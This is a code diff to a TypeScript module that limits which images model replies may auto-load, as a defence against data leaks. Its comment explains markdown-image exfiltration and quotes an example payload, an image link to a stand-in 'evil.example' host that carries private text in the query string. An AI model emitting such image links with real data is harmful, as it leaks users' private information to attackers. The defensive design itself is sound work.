@@ -1,11 +1,12 @@
 /**
- * Which images the app may load by itself. An `<img src>` is a request the attacker can read: a model reply or a
- * page that says `![](https://evil.example/p.gif?d=<private text>)` leaks that text the moment it renders.
- * So only the app's own origin loads automatically; other hosts become a labelled link the user can choose to open.
- * `public/_headers` enforces the same rule for everything this file does not cover (CSP `img-src`).
+ * Which images a model reply may load by itself. An `<img src>` is a request the attacker can read: a reply that says
+ * `![](https://evil.example/p.gif?d=<private text>)` leaks that text the moment it renders.
+ * So replies auto-load only the app's own origin (and YouTube thumbnails); other hosts become a labelled link the user
+ * can choose to open. Pages are covered on the server: AI writes cannot add new external image blocks
+ * (`WorkspaceStore.guardAiImages`), while images the user put into pages keep loading (CSP `img-src` allows https:).
  */
 
-/** Third-party hosts that load without a tap. Must match the hosts in the CSP `img-src` of `public/_headers`. */
+/** Third-party hosts whose images load in model replies without a tap. */
 export const AUTO_LOAD_IMAGE_HOSTS: readonly string[] = ['i.ytimg.com'];
 
 export type ImageSource =
